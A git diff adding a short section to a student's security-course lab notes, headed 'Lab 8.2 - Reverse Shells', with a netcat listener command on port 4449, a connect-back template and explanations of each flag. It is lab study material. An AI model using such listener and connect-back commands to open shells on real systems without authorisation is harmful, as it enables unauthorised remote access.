@@ -28,3 +28,21 @@ Using the capture filter for `tcp port 80` and then filter by `tcp.stream eq 1` 
 
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/c323e149-840a-4ac0-9c82-a4231f8511f5)
 
+
+# Lab 8.2 - Reverse Shells
+
+Created a listener on tcp port 4449 on my kali box
+```
+nc -nlvp 4449
+```
+Template: `nc [IP address of listener] 4449`
+
+`nc`: This is the Netcat command, a versatile networking tool used for reading from and writing to network connections using TCP or UDP.
+
+> `-n`: This option tells Netcat not to do any DNS resolution. It ensures that Netcat doesn't try to resolve names, which can speed up operations and is useful when working with IP addresses directly.
+
+> `-l`: This puts Netcat into listening mode, where it waits for incoming connections.
+
+> `-v`: Verbose mode. Netcat will provide more detailed information about the connection and any data that is received.
+
+`-p 4449`: This specifies the port number on which Netcat will listen. In this case, it's port 4449.
